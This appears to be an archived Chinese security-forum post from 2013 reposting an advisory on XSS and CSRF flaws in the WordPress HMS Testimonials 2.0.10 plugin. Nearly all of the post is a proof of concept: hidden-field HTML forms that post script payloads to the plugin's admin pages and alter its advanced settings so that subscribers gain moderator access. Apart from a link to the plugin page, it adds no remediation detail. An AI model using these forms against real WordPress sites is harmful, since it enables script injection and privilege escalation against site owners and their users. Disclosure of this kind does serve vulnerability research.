@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>WordPress HMS Testimonials 2.0.10 XSS / CSRF漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>WordPress HMS Testimonials 2.0.10 XSS / CSRF漏洞</h1>
+
+<div class="meta">
+
+作者：xiaowei
+
+<br>
+
+发布时间：2013-08-10 10:01:22
+
+<br>
+
+浏览：3945
+
+&nbsp;&nbsp;
+
+评论：13
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">WordPress HMS Testimonials 2.0.10 XSS / CSRF漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-08-10 10:01:22</span>
+<span class="meta_comments"><a href="articles-23842.html#comments">13</a></span>
+                        <span class="meta_author"><a href="members-profile-6116.html" title="xiaowei" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xiaowei</a></span>
+                        <span class="meta_eyes">3945</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">原文地址:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.1337day.com%2Fexploit%2F21090" target="_blank">http://www.1337day.com/exploit/21090</a><br>
+<br>
+<br>
+<br>
+测试方法：<br>
+<br>
+Proof of Concept<br>
+========================<br>
+1. Testimonial<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-addnew"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="name" value="&lt;script&gt;alert('xss')&lt;/script&gt;"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="image" value="&lt;script&gt;alert('xss')&lt;/script&gt;"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="testimonial_date" value="08/08/2013"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="url" value="&lt;script&gt;alert(String.fromCharCode(88,83,83))&lt;/script&gt;"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="testimonial" value="&lt;script&gt;alert('xss')&lt;/script&gt;"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="display" value="1"&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Save Testimonial"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+2. Group<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-addnewgroup&amp;noheader=true"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="name" value="New group"&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Save Group"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+3.1. Settings - Default<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-settings"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="active_links_nofollow" value="1"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="image_width" value='100'&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="image_height" value='100'&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="date_format" value='m/d/Y"&gt;&lt;script&gt;alert(3)&lt;/script&gt;'&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="testimonial_container" value='div'&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="recaptcha_publickey" value=""&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="recaptcha_privatekey" value=""&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Save Settings (Default)"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+3.2. Settings - Advanced<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-settings-advanced"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="moderator" value="subscriber"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="roles" value="subscriber"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="num_users_can_create" value="9999"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="autoapprove" value="subscriber"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="moderators_can_access_settings" value="1"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="js_load" value="1"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="roleorder[]" value="editor"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="roleorder[]" value="author"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="roleorder[]" value="contributor"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="roleorder[]" value="subscriber"&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Save Settings (Advanced)"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+3.3. Settings - Custom Fields<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-settings-fields"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="name" value="xss"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="type" value="textarea"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="showonform" value="1"&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Save Settings (Custom Fields)"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+3.4. Settings - Template<br>
+&lt;form method="post" action="http://wordpress/wp-admin/admin.php?page=hms-testimonials-templates-new"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="name" value="New template&lt;script&gt;alert('xss')&lt;/script&gt;"&gt;<br>
+&nbsp; &nbsp; &lt;input type="hidden" name="item[]" value="system_id"&gt;<br>
+&nbsp; &nbsp; &lt;input type="submit" name="save" value="Settings Templates (Save)"&gt;<br>
+&lt;/form&gt;<br>
+<br>
+<br>
+厂商补丁：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwordpress.org%2Fplugins%2Fhms-testimonials%2F" target="_blank">http://wordpress.org/plugins/hms-testimonials/</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/61/16_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6116.html"><span>xiaowei</span></a><span class="posts">29篇文章</span><span class="posts">563篇回复</span><span class="verify"><img src="/images/certification.png" alt="浙江省台州市路桥区峰江中学 学生" title="浙江省台州市路桥区峰江中学 学生"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/xiaowei2b" target="_blank"></a><li><a href="http://weibo.com/xiaowei2b" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/xiaowei2b" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
